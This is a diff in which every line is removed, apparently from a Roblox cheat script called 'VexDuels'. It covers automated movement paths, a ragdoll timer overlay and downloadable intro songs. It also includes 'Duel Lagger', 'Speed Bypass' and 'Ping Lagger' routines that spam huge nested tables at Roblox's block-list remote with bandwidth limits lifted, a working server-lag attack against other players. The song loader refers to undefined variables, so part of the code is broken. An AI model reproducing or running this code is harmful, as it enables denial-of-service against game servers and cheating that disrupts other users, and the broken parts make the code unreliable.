-    end)
-end
-
-local orientConstraint = {
-    hiddenPart = nil, targetAttach = nil, alignOrient = nil,
-    charAttach = nil, charAttachOwned = false, originalAutoRotate = true,
-}
-
-local function cleanupOrientConstraint()
-    if orientConstraint.hiddenPart then
-        pcall(function() orientConstraint.hiddenPart:Destroy() end)
-    end
-    if orientConstraint.charAttachOwned and orientConstraint.charAttach
-        and orientConstraint.charAttach.Parent then
-        pcall(function() orientConstraint.charAttach:Destroy() end)
-    end
-    local humanoid = getHum()
-    if humanoid and orientConstraint.originalAutoRotate ~= nil then
-        pcall(function() humanoid.AutoRotate = orientConstraint.originalAutoRotate end)
-    end
-    orientConstraint.originalAutoRotate = nil
-    orientConstraint.alignOrient = nil
-    orientConstraint.targetAttach = nil
-    orientConstraint.hiddenPart = nil
-    orientConstraint.charAttach = nil
-    orientConstraint.charAttachOwned = false
-end
-
-local function setupOrientConstraint()
-    local root, humanoid = getHRP(), getHum()
-    if not root or not humanoid then return end
-    cleanupOrientConstraint()
-
-    local hiddenPart = Instance.new("Part")
-    hiddenPart.Name = "TerrainHelper"
-    hiddenPart.Anchored = true
-    hiddenPart.CanCollide, hiddenPart.CanQuery, hiddenPart.CanTouch = false, false, false
-    hiddenPart.Transparency = 1
-    hiddenPart.Size = Vector3.new(0.1, 0.1, 0.1)
-    hiddenPart.CFrame = CFrame.new(0, -1000, 0)
-    hiddenPart.Parent = workspace:FindFirstChild("Terrain") or workspace
-
-    local targetAttach = Instance.new("Attachment")
-    targetAttach.Name = "RootAttachment"
-    targetAttach.Parent = hiddenPart
-
-    local charAttach = root:FindFirstChild("RootRigAttachment")
-    local charAttachOwned = false
-    if not charAttach then
-        charAttach = Instance.new("Attachment")
-        charAttach.Name = "RootRigAttachment"
-        charAttach.Parent = root
-        charAttachOwned = true
-    end
-
-    local alignOrient = Instance.new("AlignOrientation")
-    alignOrient.Name = "PhysicsConstraint"
-    alignOrient.Mode = Enum.OrientationAlignmentMode.OneAttachment
-    alignOrient.Attachment0 = charAttach
-    alignOrient.CFrame = CFrame.lookAt(root.Position, root.Position + Vector3.new(-1, 0, 0))
-    alignOrient.MaxTorque = math.huge
-    alignOrient.MaxAngularVelocity = 90
-    alignOrient.Responsiveness = 10
-    alignOrient.RigidityEnabled = false
-    alignOrient.PrimaryAxisOnly = false
-    alignOrient.Parent = hiddenPart
-
-    orientConstraint.hiddenPart = hiddenPart
-    orientConstraint.targetAttach = targetAttach
-    orientConstraint.charAttach = charAttach
-    orientConstraint.charAttachOwned = charAttachOwned
-    orientConstraint.alignOrient = alignOrient
-    orientConstraint.originalAutoRotate = humanoid.AutoRotate
-    humanoid.AutoRotate = false
-end
-
-local function updateOrientConstraint(root)
-    local ao = orientConstraint.alignOrient
-    if ao and ao.Parent and root then
-        ao.CFrame = CFrame.lookAt(root.Position, root.Position + Vector3.new(-1, 0, 0))
-    end
-end
-
-local function engageAssists()
-    lockMovement()
-    local ok = pcall(setupOrientConstraint)
-    if not ok then
-        pcall(cleanupOrientConstraint)
-        unlockMovement()
-        return false
-    end
-    return true
-end
-local function releaseAssists()
-    unlockMovement()
-    cleanupOrientConstraint()
-end
-
-hubConnect(LP.CharacterRemoving, function()
-    if AP.L then pcall(function() AP.stopL() end) end
-    if AP.R then pcall(function() AP.stopR() end) end
-    pcall(releaseAssists)
-end)
-
-hubConnect(LP.CharacterAdded, function()
-    destroySpeedActuator()
-    if not (AP.L or AP.R) then pcall(releaseAssists) end
-end)
-
-local alConn, arConn = nil, nil
-local alPhase, arPhase = 1, 1
-
-AP.stopL = function()
-    if alConn then alConn:Disconnect(); alConn = nil end
-    alPhase = 1
-    AP.L = false
-    haltMovement(getHRP(), getHum())
-    clearAutoRouteMotion()
-    destroySpeedActuator()
-    if not AP.R then releaseAssists() end
-    if AP.lRef and AP.lRef.SetVisual then AP.lRef.SetVisual(false) end
-end
-
-AP.stopR = function()
-    if arConn then arConn:Disconnect(); arConn = nil end
-    arPhase = 1
-    AP.R = false
-    haltMovement(getHRP(), getHum())
-    clearAutoRouteMotion()
-    destroySpeedActuator()
-    if not AP.L then releaseAssists() end
-    if AP.rRef and AP.rRef.SetVisual then AP.rRef.SetVisual(false) end
-end
-
-AP.startL = function()
-    if alConn then alConn:Disconnect() end
-    alPhase = 1
-    AP.L = true
-    if pathIsAutoPlay() then engageAssists() end
-    alConn = RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function(dt)
-        if not AP.L then return end
-        local root, humanoid = getHRP(), getHum()
-        if not root or not humanoid then return end
-        if pathIsAutoPlay() then updateOrientConstraint(root) end
-
-        if not pathIsAutoPlay() then
-            local reached, hit = routeStep(alPhase == 1 and NORMAL_L1 or NORMAL_L2)
-            if not reached then return end
-            if alPhase == 1 then alPhase = 2 return end
-            if hit then hit.CFrame = CFrame.new(hit.Position) end
-            tryAutoRouteSteal()
-            AP.stopL()
-            return
-        end
-
-        if alPhase == 1 then
-            local d = flatTo(root, Waypoints.L1)
-            if d.Magnitude < 1 then alPhase = 2 return end
-            driveTowards(root, humanoid, d.Unit, forwardSpeed(), dt)
-
-        elseif alPhase == 2 then
-            local d = flatTo(root, Waypoints.LEND)
-            if d.Magnitude < 1 then
-                alPhase = 0
-                haltMovement(root, humanoid)
-                task.delay(0.2, function() if AP.L then alPhase = 3 end end)
-                return
-            end
-            driveTowards(root, humanoid, d.Unit, forwardSpeed(), dt)
-
-        elseif alPhase == 0 then
-            return
-
-        elseif alPhase == 3 then
-            local d = flatTo(root, Waypoints.L1)
-            if d.Magnitude < 1 then alPhase = 4 return end
-            driveTowards(root, humanoid, d.Unit, returnSpeed(), dt)
-
-        elseif alPhase == 4 then
-            local d = flatTo(root, Waypoints.LFINAL)
-            if d.Magnitude < 1 then
-                haltMovement(root, humanoid)
-                AP.stopL()
-                return
-            end
-            driveTowards(root, humanoid, d.Unit, returnSpeed(), dt)
-        end
-    end))
-end
-
-AP.startR = function()
-    if arConn then arConn:Disconnect() end
-    arPhase = 1
-    AP.R = true
-    if pathIsAutoPlay() then engageAssists() end
-    arConn = RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function(dt)
-        if not AP.R then return end
-        local root, humanoid = getHRP(), getHum()
-        if not root or not humanoid then return end
-        if pathIsAutoPlay() then updateOrientConstraint(root) end
-
-        if not pathIsAutoPlay() then
-            local reached, hit = routeStep(arPhase == 1 and NORMAL_R1 or NORMAL_R2)
-            if not reached then return end
-            if arPhase == 1 then arPhase = 2 return end
-            if hit then
-                hit.CFrame = CFrame.new(hit.Position) * CFrame.Angles(0, math.rad(180), 0)
-            end
-            tryAutoRouteSteal()
-            AP.stopR()
-            return
-        end
-
-        if arPhase == 1 then
-            local d = flatTo(root, Waypoints.R1)
-            if d.Magnitude < 1 then arPhase = 2 return end
-            driveTowards(root, humanoid, d.Unit, forwardSpeed(), dt)
-
-        elseif arPhase == 2 then
-            local d = flatTo(root, Waypoints.REND)
-            if d.Magnitude < 1 then
-                arPhase = 0
-                haltMovement(root, humanoid)
-                task.delay(0.2, function() if AP.R then arPhase = 3 end end)
-                return
-            end
-            driveTowards(root, humanoid, d.Unit, forwardSpeed(), dt)
-
-        elseif arPhase == 0 then
-            return
-
-        elseif arPhase == 3 then
-            local d = flatTo(root, Waypoints.R1)
-            if d.Magnitude < 1 then arPhase = 4 return end
-            driveTowards(root, humanoid, d.Unit, returnSpeed(), dt)
-
-        elseif arPhase == 4 then
-            local d = flatTo(root, Waypoints.RFINAL)
-            if d.Magnitude < 1 then
-                haltMovement(root, humanoid)
-                AP.stopR()
-                return
-            end
-            driveTowards(root, humanoid, d.Unit, returnSpeed(), dt)
-        end
-    end))
-end
-
-local function safeBlocked()
-    if _G._RaVeSafeMode and _G._RaVeSafeMode.IsLocked then
-        local ok, locked = pcall(_G._RaVeSafeMode.IsLocked)
-        if ok and locked then
-            pcall(_G._RaVeSafeMode.ForceStop)
-            return true
-        end
-    end
-    return false
-end
-
-local function setAutoLeft(on)
-    if on and safeBlocked() then return end
-    if on then
-        if AP.R then AP.stopR() end
-        AP.startL()
-    else
-        AP.stopL()
-    end
-end
-local function setAutoRight(on)
-    if on and safeBlocked() then return end
-    if on then
-        if AP.L then AP.stopL() end
-        AP.startR()
-    else
-        AP.stopR()
-    end
-end
-
-_G._VynxStartFullAutoLeft  = function() setAutoLeft(true)   end
-_G._VynxStopFullAutoLeft   = function() setAutoLeft(false)  end
-_G._VynxStartFullAutoRight = function() setAutoRight(true)  end
-_G._VynxStopFullAutoRight  = function() setAutoRight(false) end
-_G._VynxToggleAutoLeft     = function() setAutoLeft(not AP.L)  end
-_G._VynxToggleAutoRight    = function() setAutoRight(not AP.R) end
-_G._AdaptSetAutoLeft  = setAutoLeft
-_G._AdaptSetAutoRight = setAutoRight
-
-_G._VynxOnPathModeChanged = function()
-    setAutoLeft(false)
-    setAutoRight(false)
-    pathIsAutoPlay()
-end
-
-hubConnect(UIS.InputBegan, function(input, gp)
-    if gp then return end
-    if not _isBindableInput(input) then return end
-    if waitingForKey then return end
-    local kc = input.KeyCode
-    if Keybinds.AutoLeft and Keybinds.AutoLeft ~= Enum.KeyCode.Unknown
-        and kc == Keybinds.AutoLeft then
-        setAutoLeft(not AP.L)
-    elseif Keybinds.AutoRight and Keybinds.AutoRight ~= Enum.KeyCode.Unknown
-        and kc == Keybinds.AutoRight then
-        setAutoRight(not AP.R)
-    end
-end)
-
-_G._VexDuelsAutoPathActive = function()
-    return AP.L == true or AP.R == true
-end
-
-_G._VexDuelsAutoPathRuntime = {
-    Destroy = function()
-        pcall(AP.stopL); pcall(AP.stopR)
-        pcall(releaseAssists)
-        destroySpeedActuator()
-        for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-        _conns = {}
-        _G._VexDuelsAutoPathRuntime = nil
-    end,
-}
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsRagdollCDRuntime and _G._VexDuelsRagdollCDRuntime.Destroy then
-        pcall(_G._VexDuelsRagdollCDRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    local HIT_TIME    = 2.6
-    local MEDUSA_TIME = 4.5
-
-    local lbl = nil
-
-    local function accent()
-        return _G._VexDuelsAccent or _G._AdaptESPColor or Color3.fromRGB(46, 166, 255)
-    end
-
-    local function buildTag(char)
-        if not char then return end
-        local head = char:FindFirstChild("Head") or char:WaitForChild("Head", 5)
-        if not head then return end
-        local old = head:FindFirstChild("RaVeRagdollBB")
-        if old then old:Destroy() end
-
-        local bb = Instance.new("BillboardGui", head)
-        bb.Name           = "RaVeRagdollBB"
-        bb.Size           = UDim2.new(0, 120, 0, 44)
-        bb.StudsOffset    = Vector3.new(0, 4.4, 0)
-        bb.AlwaysOnTop    = true
-        bb.ResetOnSpawn   = false
-        bb.LightInfluence = 0
-
-        local t = Instance.new("TextLabel", bb)
-        t.Size                   = UDim2.new(1, 0, 1, 0)
-        t.BackgroundTransparency = 1
-        t.Text                   = ""
-        t.Font                   = Enum.Font.GothamBlack
-        t.TextScaled             = true
-        t.TextColor3             = Color3.fromRGB(255, 255, 255)
-        t.TextStrokeTransparency = 0
-        t.TextStrokeColor3       = Color3.fromRGB(0, 0, 0)
-        local g = Instance.new("UIGradient", t)
-        g.Name  = "CDTint"
-        g.Color = ColorSequence.new(accent())
-        lbl = t
-    end
-
-    if LP.Character then buildTag(LP.Character) end
-    hubConnect(LP.CharacterAdded, function(char)
-        task.wait(0.3)
-        pcall(function() buildTag(char) end)
-    end)
-
-    _G._VexDuelsRefreshRagdollCDColor = function()
-        if lbl and lbl.Parent then
-            local g = lbl:FindFirstChild("CDTint")
-            if g then g.Color = ColorSequence.new(accent()) end
-        end
-    end
-
-    local function isMedusa(char)
-        if not char then return false end
-        for _, part in ipairs(char:GetDescendants()) do
-            if part:IsA("BasePart")
-                and part.Anchored
-                and (part.Name == "HumanoidRootPart" or part.Transparency == 1) then
-                return true
-            end
-        end
-        return false
-    end
-
-    local function isDown(hum)
-        if not hum then return false end
-        local st = hum:GetState()
-        return hum.PlatformStand
-            or st == Enum.HumanoidStateType.Physics
-            or st == Enum.HumanoidStateType.Ragdoll
-            or st == Enum.HumanoidStateType.FallingDown
-    end
-
-    local function hasRagdollMarker(char, hum)
-        if isDown(hum) then return true end
-        for _, holder in ipairs({char, hum}) do
-            for _, name in ipairs({"Ragdoll", "Ragdolled", "IsRagdolled", "Stun", "Stunned"}) do
-                local attr = holder:GetAttribute(name)
-                if attr == true or (type(attr) == "number" and attr > 0) then return true end
-                local value = holder:FindFirstChild(name, true)
-                if value and value:IsA("BoolValue") and value.Value then return true end
-                if value and (value:IsA("NumberValue") or value:IsA("IntValue")) and value.Value > 0 then return true end
-            end
-        end
-        local endTime = LP:GetAttribute("RagdollEndTime")
-        if endTime and (endTime - workspace:GetServerTimeNow()) > 0 then return true end
-        return false
-    end
-
-    local active, locked, wasTriggered = false, false, false
-    local startedAt, endsAt, total, goUntil = 0, 0, HIT_TIME, 0
-
-    hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-        local char = LP.Character
-        local hum  = char and char:FindFirstChildOfClass("Humanoid")
-        local root = char and char:FindFirstChild("HumanoidRootPart")
-
-        _G._RaVeRagdollCountdown = _G._VynxRagdollCountdown == true
-        if _G._VynxRagdollCountdown ~= true then
-            if lbl and lbl.Parent and lbl.Text ~= "" then lbl.Text = "" end
-            active, locked, wasTriggered, goUntil = false, false, false, 0
-            return
-        end
-
-        if not lbl or not lbl.Parent then
-            if char then pcall(function() buildTag(char) end) end
-            return
-        end
-
-        if not hum or not root or hum.Health <= 0 then
-            if active then active = false; lbl.Text = "" end
-            return
-        end
-
-        local now       = tick()
-        local medusa    = isMedusa(char)
-        local triggered = hasRagdollMarker(char, hum) or medusa
-
-        if triggered and not wasTriggered and not active and not locked then
-            active    = true
-            total     = medusa and MEDUSA_TIME or HIT_TIME
-            startedAt = now
-            endsAt    = startedAt + total
-            lbl.Text  = string.format("%.1f", total)
-        elseif active and medusa and total ~= MEDUSA_TIME then
-            total  = MEDUSA_TIME
-            endsAt = startedAt + total
-        end
-
-        wasTriggered = triggered
-        if not triggered and not active then locked = false end
-
-        if active then
-            local left = endsAt - now
-            if left <= 0 then
-                active   = false
-                locked   = true
-                lbl.Text = "GO"
-                goUntil  = now + 0.65
-            else
-                lbl.Text = string.format("%.1f", left)
-            end
-        elseif goUntil > 0 and now >= goUntil then
-            lbl.Text = ""
-            goUntil  = 0
-        end
-    end))
-
-    _G._RaVeRagdollTimer = {
-        setTimes = function(hit, medusa)
-            if type(hit)    == "number" then HIT_TIME    = hit end
-            if type(medusa) == "number" then MEDUSA_TIME = medusa end
-        end,
-    }
-
-    _G._VexDuelsRagdollCDRuntime = {
-        Destroy = function()
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            local char = LP.Character
-            local head = char and char:FindFirstChild("Head")
-            local bb = head and head:FindFirstChild("RaVeRagdollBB")
-            if bb then pcall(function() bb:Destroy() end) end
-            lbl = nil
-            _G._VexDuelsRagdollCDRuntime = nil
-        end,
-    }
-end)()
-
-
-;(function()
-
-    local SoundService = game:GetService("SoundService")
-    local TweenService = game:GetService("TweenService")
-
-    _G._VexDuelsIntroSongOrder = {
-        "Off",
-        "Song 1", "Song 2", "Song 3", "Song 4", "Song 5", "Song 6",
-        "Song 7", "Song 8", "Song 9", "Song 10", "Song 11", "Song 12",
-        "Song 13", "Song 14", "Song 15", "Song 16",
-    }
-
-    _G._VexDuelsIntroSongs = {
-        ["Song 1"]  = { url = "https://files.catbox.moe/rcgr9f.mp3", file = "VexDuelsIntroSong_rcgr9f.mp3" },
-        ["Song 2"]  = { url = "https://files.catbox.moe/18dpz9.mp3", file = "VexDuelsIntroSong_18dpz9.mp3" },
-        ["Song 3"]  = { url = "https://files.catbox.moe/2obj4i.mp3", file = "VexDuelsIntroSong_2obj4i.mp3" },
-        ["Song 4"]  = { url = "https://files.catbox.moe/dqcahr.mp3", file = "VexDuelsIntroSong_dqcahr.mp3" },
-        ["Song 5"]  = { url = "https://files.catbox.moe/pza10u.mp3", file = "VexDuelsIntroSong_pza10u.mp3" },
-        ["Song 6"]  = { url = "https://files.catbox.moe/ul7tt5.mp3", file = "VexDuelsIntroSong_ul7tt5.mp3" },
-        ["Song 7"]  = { url = "https://files.catbox.moe/fhwgff.mp3", file = "VexDuelsIntroSong_fhwgff.mp3" },
-        ["Song 8"]  = { url = "https://files.catbox.moe/kq5dc7.mp3", file = "VexDuelsIntroSong_kq5dc7.mp3" },
-        ["Song 9"]  = { url = "https://files.catbox.moe/9tcnu0.mp3", file = "VexDuelsIntroSong_9tcnu0.mp3" },
-        ["Song 10"] = { url = "https://files.catbox.moe/k3loa6.mp3", file = "VexDuelsIntroSong_k3loa6.mp3" },
-        ["Song 11"] = { url = "https://files.catbox.moe/fri8xn.mp3", file = "VexDuelsIntroSong_fri8xn.mp3" },
-        ["Song 12"] = { url = "https://files.catbox.moe/d3krby.mp3", file = "VexDuelsIntroSong_d3krby.mp3" },
-        ["Song 13"] = { url = "https://files.catbox.moe/pvx0up.mp3", file = "VexDuelsIntroSong_pvx0up.mp3" },
-        ["Song 14"] = { url = "https://files.catbox.moe/bsnqf4.mp3", file = "VexDuelsIntroSong_bsnqf4.mp3" },
-        ["Song 15"] = { url = "https://files.catbox.moe/ob69m0.mp3", file = "VexDuelsIntroSong_ob69m0.mp3" },
-        ["Song 16"] = { url = "https://files.catbox.moe/jrppsj.mp3", file = "VexDuelsIntroSong_jrppsj.mp3" },
-    }
-
-    local INTRO_VOLUME = 0.65
-    local MAX_PLAY     = 10
-
-    if not _G._VexDuelsIntroSongs[_G._VexDuelsIntroSong] and _G._VexDuelsIntroSong ~= "Off" then
-        _G._VexDuelsIntroSong = "Song 1"
-    end
-    _G._VexDuelsIntroSongCache = _G._VexDuelsIntroSongCache or {}
-    _G._VexDuelsIntroSongToken = _G._VexDuelsIntroSongToken or 0
-
-    _G._VexDuelsStopIntroSong = function()
-        _G._VexDuelsIntroSongToken = (_G._VexDuelsIntroSongToken or 0) + 1
-        local snd = _G._VexDuelsIntroSound
-        _G._VexDuelsIntroSound = nil
-        if snd then
-            pcall(function() snd:Stop() end)
-            pcall(function() snd:Destroy() end)
-        end
-    end
-
-    _G._VexDuelsFadeIntroSong = function(dur)
-        dur = tonumber(dur) or 0.42
-        local snd = _G._VexDuelsIntroSound
-        _G._VexDuelsIntroSongToken = (_G._VexDuelsIntroSongToken or 0) + 1
-        _G._VexDuelsIntroSound = nil
-        if not snd then return end
-        pcall(function()
-            TweenService:Create(snd, TweenInfo.new(dur, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Volume = 0}):Play()
-        end)
-        task.delay(dur + 0.05, function()
-            pcall(function() snd:Stop() end)
-            pcall(function() snd:Destroy() end)
-        end)
-    end
-
-    _G._VexDuelsGetIntroSongAsset = function(name)
-        local entry = _G._VexDuelsIntroSongs[name]
-        if not entry then return nil end
-        if _G._VexDuelsIntroSongCache[name] then return _G._VexDuelsIntroSongCache[name] end
-
-        local asset = getcustomasset or getsynasset
-        if type(asset) ~= "function" or type(writefile) ~= "function" then return nil end
-
-        local onDisk = false
-        pcall(function()
-            onDisk = type(isfile) == "function" and isfile(entry.file) and true or false
-        end)
-        if not onDisk then
-            if not ok or type(body) ~= "string" or #body == 0 then return nil end
-            if not pcall(writefile, entry.file, body) then return nil end
-        end
-
-        local ok, id = pcall(asset, entry.file)
-        if not ok or not id then return nil end
-        _G._VexDuelsIntroSongCache[name] = id
-        return id
-    end
-
-    _G._VexDuelsPlayIntroSong = function(name, preview)
-        _G._VexDuelsStopIntroSong()
-        if name == nil then name = _G._VexDuelsIntroSong end
-        if name == "Off" then _G._VexDuelsIntroSong = "Off"; return end
-        if not _G._VexDuelsIntroSongs[name] then return end
-        _G._VexDuelsIntroSong = name
-
-        local token = _G._VexDuelsIntroSongToken
-        task.spawn(function()
-            local id = _G._VexDuelsGetIntroSongAsset(name)
-            if token ~= _G._VexDuelsIntroSongToken or not id then return end
-            local snd = Instance.new("Sound")
-            snd.Name    = preview and "VexDuelsIntroPreview" or "VexDuelsIntroMusic"
-            snd.SoundId = id
-            snd.Volume  = INTRO_VOLUME
-            snd.Looped  = false
-            snd.Parent  = SoundService
-            _G._VexDuelsIntroSound = snd
-            pcall(function() snd:Play() end)
-            task.delay(MAX_PLAY - 1, function()
-                if token == _G._VexDuelsIntroSongToken then _G._VexDuelsFadeIntroSong(1) end
-            end)
-        end)
-    end
-
-    _G._RaVeIntroSong         = _G._VexDuelsIntroSong
-    _G._RaVeIntroSongOrder    = _G._VexDuelsIntroSongOrder
-    _G._RaVeIntroSongs        = _G._VexDuelsIntroSongs
-    _G._RaVePlayIntroSong     = _G._VexDuelsPlayIntroSong
-    _G._RaVeStopIntroSong     = _G._VexDuelsStopIntroSong
-    _G._RaVeGetIntroSongAsset = _G._VexDuelsGetIntroSongAsset
-end)()
-
-
-;(function()
-
-    local Players       = game:GetService("Players")
-    local RunService    = game:GetService("RunService")
-    local UIS           = game:GetService("UserInputService")
-    local TweenService  = game:GetService("TweenService")
-    local NetworkClient  = game:GetService("NetworkClient")
-    local LP = Players.LocalPlayer
-
-    local isPhone = UIS.TouchEnabled and not UIS.KeyboardEnabled
-    local _cam0 = workspace.CurrentCamera
-    local _vp0  = _cam0 and _cam0.ViewportSize or Vector2.new(1280, 720)
-    local isSmall = isPhone and math.min(_vp0.X, _vp0.Y) < 600
-
-    local function accent() return _G._VexDuelsAccent or Color3.fromRGB(235, 235, 235) end
-    local function isGamepad(input)
-        local t = input.UserInputType
-        return t == Enum.UserInputType.Gamepad1 or t == Enum.UserInputType.Gamepad2
-            or t == Enum.UserInputType.Gamepad3 or t == Enum.UserInputType.Gamepad4
-    end
-
-    local C_CARD    = Color3.fromRGB(22, 22, 22)
-    local C_KEY     = Color3.fromRGB(30, 30, 30)
-    local C_CTRL    = Color3.fromRGB(26, 26, 26)
-    local C_LINE    = Color3.fromRGB(78, 78, 78)
-    local C_DIM     = Color3.fromRGB(138, 138, 138)
-    local C_TXT     = Color3.fromRGB(245, 245, 245)
-    local GLASS_TR  = 0.22
-
-    _G._VexDuelsDuelLagger  = _G._VexDuelsDuelLagger  or { enabled = false, mode = "LOW", key = "T", scale = 1.0, minimized = false, locked = false }
-    if not _G._VexDuelsDuelLagger.mode then _G._VexDuelsDuelLagger.mode = "LOW" end
-    if not tonumber(_G._VexDuelsDuelLagger.scale) then _G._VexDuelsDuelLagger.scale = 1.0 end
-    _G._VexDuelsSpeedBypass = _G._VexDuelsSpeedBypass or { enabled = false, power = 100000, key = nil }
-    if not tonumber(_G._VexDuelsSpeedBypass.power) then _G._VexDuelsSpeedBypass.power = 100000 end
-    _G._VexDuelsSpeedBypass.power = math.clamp(math.floor(_G._VexDuelsSpeedBypass.power), 10000, 150000)
-    _G._VexDuelsPingLagger  = _G._VexDuelsPingLagger  or { enabled = false, speed = 100000, interval = 0.125, autoBrainrot = false, key = nil }
-    _G._VexDuelsPanelOpen   = _G._VexDuelsPanelOpen   or {}
-    _G._VexDuelsPanelPos    = _G._VexDuelsPanelPos    or {}
-
-    local function blockRemote()
-        local rrs = game:FindFirstChild("RobloxReplicatedStorage")
-        if not rrs then return nil end
-        for _, name in ipairs({ "SetPlayerBlockList", "UpdatePlayerBlockList", "SetBlockList", "UpdateBlockList" }) do
-            local r = rrs:FindFirstChild(name)
-            if r and r:IsA("RemoteEvent") then return r end
-        end
-        for _, c in ipairs(rrs:GetChildren()) do
-            if c:IsA("RemoteEvent") and c.Name:find("Block") then return c end
-        end
-        return nil
-    end
-    local function fireBlockList(payload)
-        local r = blockRemote()
-        if not r then return false end
-        return pcall(function() r:FireServer(payload) end)
-    end
-
-    local SB_DEPTH = 90
-    local SB_DELAY = 0.12
-    local sbState = { running = false, thread = nil, bomb = nil }
-    local function sbBuild(power, depth)
-        local maintable = {}
-        local spammed = { {} }
-        local z = spammed[1]
-        for _ = 1, depth do local t = {}; table.insert(z, t); z = t end
-        local maximum = math.floor((power or 100000) / (depth + 2))
-        for _ = 1, maximum do table.insert(maintable, spammed) end
-        return maintable
-    end
-    local function sbFire(bomb)
-        local rrs = game:FindFirstChild("RobloxReplicatedStorage")
-        local direct = rrs and rrs:FindFirstChild("SetPlayerBlockList")
-        if direct then
-            pcall(function() direct:FireServer(bomb) end)
-        else
-            fireBlockList(bomb)
-        end
-    end
-    local function sbStop()
-        if not sbState.running then return end
-        sbState.running = false
-        if sbState.thread then pcall(function() task.cancel(sbState.thread) end); sbState.thread = nil end
-        sbState.bomb = nil
-        pcall(function() NetworkClient:SetOutgoingKBPSLimit(0) end)
-    end
-    local function sbStart()
-        if sbState.running then return end
-        sbState.running = true
-        pcall(function() NetworkClient:SetOutgoingKBPSLimit(math.huge) end)
-        local power = math.clamp(tonumber(_G._VexDuelsSpeedBypass and _G._VexDuelsSpeedBypass.power) or 100000, 10000, 150000)
-        sbState.bomb = sbBuild(power, SB_DEPTH)
-        sbState.thread = task.spawn(function()
-            while sbState.running do
-                if sbState.bomb then sbFire(sbState.bomb) end
-                task.wait(SB_DELAY)
-            end
-        end)
-    end
-    _G._VexDuelsSpeedBypassApply = function(on) if on then sbStart() else sbStop() end end
-
-    local DL_MODES = { "LOW", "MID", "HIGH", "ULTRA" }
-    local DL_IS_PC = UIS.KeyboardEnabled and UIS.MouseEnabled and not UIS.TouchEnabled
-    local DL_PC = {
-        ULTRA = { amt = 270, waitTime = 0.25 },
-        HIGH  = { amt = 210, waitTime = 0.30 },
-        MID   = { amt = 140, waitTime = 0.42 },
-        LOW   = { amt = 100, waitTime = 0.55 },
-    }
-    local DL_MOBILE = {
-        ULTRA = { power = 115, waitTime = 0.14 },
-        HIGH  = { power =  48, waitTime = 0.15 },
-        MID   = { power =  38, waitTime = 0.16 },
-        LOW   = { power =  28, waitTime = 0.18 },
-    }
-    local dlThread = nil
-    local function dlBombPC(amt)
-        local main, spam = {}, { {} }
-        local z = spam[1]
-        for _ = 1, amt do local t = {}; table.insert(z, t); z = t end
-        local max = math.min(499999 / (amt + 2), 1500)
-        for _ = 1, max do table.insert(main, spam) end
-        fireBlockList(main)
-    end
-    local function dlBombMobile(power)
-        local payload, nested = {}, { {} }
-        local ptr = nested[1]
-        for _ = 1, 25 do local t = {}; table.insert(ptr, t); ptr = t end
-        local maxIter = math.min(16000, power * 60)
-        for _ = 1, maxIter do table.insert(payload, nested) end
-        fireBlockList(payload)
-    end
-    local function dlStop()
-        if dlThread then pcall(function() task.cancel(dlThread) end); dlThread = nil end
-    end
-    local function dlStart()
-        dlStop()
-        dlThread = task.spawn(function()
-            while _G._VexDuelsDuelLagger.enabled do
-                local mode = _G._VexDuelsDuelLagger.mode or "LOW"
-                if DL_IS_PC then
-                    local cfg = DL_PC[mode] or DL_PC.LOW
-                    pcall(function() NetworkClient:SetOutgoingKBPSLimit(math.huge) end)
-                    dlBombPC(cfg.amt)
-                    task.wait(cfg.waitTime)
-                else
-                    local cfg = DL_MOBILE[mode] or DL_MOBILE.LOW
-                    pcall(function() NetworkClient:SetOutgoingKBPSLimit(80000) end)
-                    dlBombMobile(cfg.power)
-                    task.wait(cfg.waitTime)
-                end
-            end
-            dlThread = nil
-        end)
-    end
-    _G._VexDuelsDuelLaggerApply = function(on)
-        if on then dlStart() else dlStop() end
-    end
-
-    local plState = { running = false, remote = nil }
-    local plBrainrotMode, plLastBrainrot, plManualOverride = false, false, false
-    local function plFindRemote() return blockRemote() end
-    local function plPayload(power)
-        local main = {}
-        local nested = { {} }
-        local current = nested[1]
-        for _ = 1, 186 do local t = {}; table.insert(current, t); current = t end
-        local maxRep = math.min(math.floor((power or 100000) / 188), 10000)
-        for _ = 1, maxRep do table.insert(main, nested) end
-        return main
-    end
-    local function plLoop()
-        local st = _G._VexDuelsPingLagger
-        local delay = tonumber(st and st.interval) or 0.125
-        while plState.running do
-            if not (plState.remote and plState.remote.Parent) then plState.remote = plFindRemote() end
-            if not plState.remote then break end
-            local ok = pcall(function()
-                plState.remote:FireServer(plPayload(tonumber(st and st.speed) or 100000))
-            end)
-            if ok then delay = math.max(delay * 0.995, 0.05) else delay = math.min(delay * 1.5, 0.5) end
-            task.wait(delay)
-        end
-        plState.running = false
-    end
-    local function plStart()
-        if plState.running then return end
-        plState.remote = plFindRemote()
-        if not plState.remote then return false end
-        plState.running = true
-        task.spawn(plLoop)
-        return true
-    end
-    local function plStop() plState.running = false end
-
-    _G._VexDuelsPingLaggerFlip = function(state, isManual)
-        state = state == true
-        local st = _G._VexDuelsPingLagger
-        if isManual then
-            plManualOverride = plBrainrotMode and not state or false
-        end
-        st.enabled = state
-        if state then
-            if plStart() == false then st.enabled = false end
-        else
-            plStop()
-        end
-        if _G._VexDuelsPingLaggerRefresh then pcall(_G._VexDuelsPingLaggerRefresh) end
-    end
-    _G._VexDuelsPingLaggerApply = function(on) _G._VexDuelsPingLaggerFlip(on, false) end
-
-    RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function()
-        local st = _G._VexDuelsPingLagger
-        if not st or not st.autoBrainrot or _G._VexDuelsPanelOpen.pingLagger ~= true then
-            if plBrainrotMode then plBrainrotMode, plLastBrainrot = false, false end
-            return
-        end
-        local char = LP.Character
-        local hum = char and char:FindFirstChildOfClass("Humanoid")
-        if not hum then return end
-        local hasBrainrot = hum.WalkSpeed < 25
-        if hasBrainrot and not plLastBrainrot then
-            plBrainrotMode, plLastBrainrot, plManualOverride = true, true, false
-            _G._VexDuelsPingLaggerFlip(true, false)
